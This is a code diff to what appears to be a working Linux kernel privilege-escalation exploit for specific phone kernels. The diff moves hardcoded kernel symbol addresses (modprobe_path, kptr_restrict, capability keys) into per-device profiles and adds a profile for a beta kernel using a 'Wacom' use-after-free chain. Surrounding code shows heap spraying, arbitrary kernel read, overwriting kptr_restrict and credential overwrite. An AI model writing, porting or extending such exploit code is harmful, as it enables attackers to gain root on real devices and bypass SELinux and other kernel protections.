@@ -45,7 +45,7 @@
 #define SYM_UIH_WORKER (g_prof.sym_uih_worker)
 #define SYM_IHE_DEFAULT (g_prof.sym_ihe_default)
 #define SYM_INJECT_EVENT (g_prof.sym_inject_event)
-#define SYM_MODPROBE_PATH 0xffffffc0827588d0ULL
+#define SYM_MODPROBE_PATH (g_prof.sym_modprobe_path)
 #define SYM_SELINUX_STATE (g_prof.sym_selinux_state)
 #define SYM_PANIC_ON_OOPS (g_prof.sym_panic_on_oops)
 #define EV_PWR_TYPE 0x16
@@ -57,6 +57,8 @@ struct o3w_profile {
     unsigned long long sym_selinux_state, sym_panic_on_oops;
     unsigned long long sym_file_systems, sym_sysfs_fs_type;
     unsigned long long sym_init_task, sym_init_cred;
+    unsigned long long sym_modprobe_path, sym_kptr_restrict;
+    unsigned long long sym_cap_keys[5];
     int uhid_data_off, uhid_waitq_self;
     int c_off_h, c_off_p, c_off_d, c_off_e;
     int ih_dev_off, ih_handler_off, ih_events_off, ihandler_event_off;
@@ -74,6 +76,9 @@ static const struct o3w_profile O3_PROFILE = {
     0xffffffc082959630ULL, 0xffffffc0826cd9e8ULL,
     0xffffffc08294cf98ULL, 0xffffffc082798008ULL,
     0xffffffc0826bf240ULL, 0xffffffc0826d2a50ULL,
+    0xffffffc0827588d0ULL, 0xffffffc0826bd9c0ULL,
+    { 0xffffffc082950908ULL, 0xffffffc082950920ULL, 0xffffffc082950938ULL,
+      0xffffffc082950950ULL, 0xffffffc082950968ULL },
     78, 4464, 0x200, 0x280, 0x322, 0x980,
     0x18, 0x20, 0x28, 0x8,
     0x28, 0xc8, 0x1e8, 0x1f0, 0x5c8, 0x5e8, 0x5ec, 0x5f0, 0x618,
@@ -97,10 +102,34 @@ static const struct o3w_profile O1C_PROFILE = {
     0xffffffc082959630ULL, 0xffffffc0826cd9e8ULL,
     0xffffffc08294cf98ULL, 0xffffffc082798008ULL,
     0xffffffc0826bf240ULL, 0xffffffc0826d2a50ULL,
+    0xffffffc0827588d0ULL, 0xffffffc0826bd9c0ULL,
+    { 0xffffffc082950908ULL, 0xffffffc082950920ULL, 0xffffffc082950938ULL,
+      0xffffffc082950950ULL, 0xffffffc082950968ULL },
     78, 4464, 0x200, 0x280, 0x322, 0x980,
     0x18, 0x20, 0x28, 0x8,
     0x28, 0xc8, 0x1e8, 0x1f0, 0x5c8, 0x5e8, 0x5ec, 0x5f0, 0x618,
     1, 1,
+};
+
+/* O3 beta (yingtian/lhasa 6.18.21 gc3cd730ba182): STATIC-ONLY candidate.
+ * The default CVE-2026-98260 chain is fixed on this kernel (POSIX timer
+ * teardown moved before exec_task_namespaces), so this profile is only
+ * selected for the Wacom chain.  Wacom UAF/HID code is byte-identical to
+ * O3_PROFILE in the static beta audit; addresses come from that audit.
+ * Keep verified=0 until a beta device has completed a real run. */
+static const struct o3w_profile O3B_PROFILE = {
+    "O3-beta-gc3cd730ba182-wacom-static",
+    0xffffffc080f77f38ULL, 0xffffffc08021e2b4ULL, 0xffffffc0801efce0ULL,
+    0xffffffc082969630ULL, 0xffffffc0826dd9e8ULL,
+    0xffffffc08295cf98ULL, 0xffffffc0827a8008ULL,
+    0xffffffc0826cf240ULL, 0xffffffc0826e2a50ULL,
+    0xffffffc0827688d0ULL, 0xffffffc0826cd9c0ULL,
+    { 0xffffffc082960908ULL, 0xffffffc082960920ULL, 0xffffffc082960938ULL,
+      0xffffffc082960950ULL, 0xffffffc082960968ULL },
+    78, 4464, 0x200, 0x280, 0x322, 0x980,
+    0x18, 0x20, 0x28, 0x8,
+    0x28, 0xc8, 0x1e8, 0x1f0, 0x5c8, 0x5e8, 0x5ec, 0x5f0, 0x618,
+    0, 0,
 };
 
 static int o3w_select_profile(void)
@@ -116,10 +145,14 @@ static int o3w_select_profile(void)
         g_prof = O3_PROFILE;
     } else if (want && !strcmp(want, "o1c")) {
         g_prof = O1C_PROFILE;
+    } else if (want && !strcmp(want, "o3b")) {
+        g_prof = O3B_PROFILE;
     } else if (strstr(u.release, "g805aa6adea19")) {
         g_prof = O3_PROFILE;
     } else if (strstr(u.release, "g284297031c53")) {
         g_prof = O1C_PROFILE;
+    } else if (strstr(u.release, "gc3cd730ba182")) {
+        g_prof = O3B_PROFILE;
     } else {
         printf("O3W_PROFILE unsupported kernel=%s\n", u.release);
         return 3;
@@ -567,11 +600,6 @@ static unsigned short g_w_code;
 static unsigned int g_w_value;
 static int g_off = -1;
 
-static const unsigned long long g_cap_keys[5] = {
-    0xffffffc082950908ULL, 0xffffffc082950920ULL, 0xffffffc082950938ULL,
-    0xffffffc082950950ULL, 0xffffffc082950968ULL,
-};
-
 static void build_anchor_payload(unsigned char *buf, unsigned long long d,
                                  unsigned long long slide, int mode,
                                  unsigned long long target)
@@ -691,7 +719,7 @@ static int spray_kmalloc2k(const unsigned char *pat)
 /* ---- M3: arbitrary read via /proc/filesystems, then cred overwrite ---- */
 #define SYM_FILE_SYSTEMS (g_prof.sym_file_systems)
 #define SYM_SYSFS_FS_TYPE (g_prof.sym_sysfs_fs_type)
-#define SYM_KPTR_RESTRICT 0xffffffc0826bd9c0ULL /* root of the real fs list (first /proc/filesystems entry) */
+#define SYM_KPTR_RESTRICT (g_prof.sym_kptr_restrict)
 #define SYM_INIT_TASK (g_prof.sym_init_task)
 #define SYM_INIT_CRED (g_prof.sym_init_cred)
 #define TS_TASKS_OFF 1608
@@ -1141,7 +1169,7 @@ int main(int argc, char **argv)
             for (int k = 0; k < 4; k++) {
                 int fd2, n2;
                 char vb[16] = "";
-                write_cred_field(0xffffffc0826bd9c0ULL + slide - 2, 0);
+                write_cred_field(SYM_KPTR_RESTRICT + slide - 2, 0);
                 usleep(60000);
                 fd2 = open("/proc/sys/kernel/kptr_restrict", O_RDONLY);
                 if (fd2 >= 0) {
@@ -1462,7 +1490,7 @@ int main(int argc, char **argv)
 
     if (mode == 6) {
         if (g_off < 0 || g_off > 4) { mlog("bad cap idx\n"); return 1; }
-        target = g_cap_keys[g_off] + slide;
+        target = g_prof.sym_cap_keys[g_off] + slide;
     } else if (mode == 5) {
         unsigned long long M = SYM_MODPROBE_PATH + slide;
         switch (g_off) {
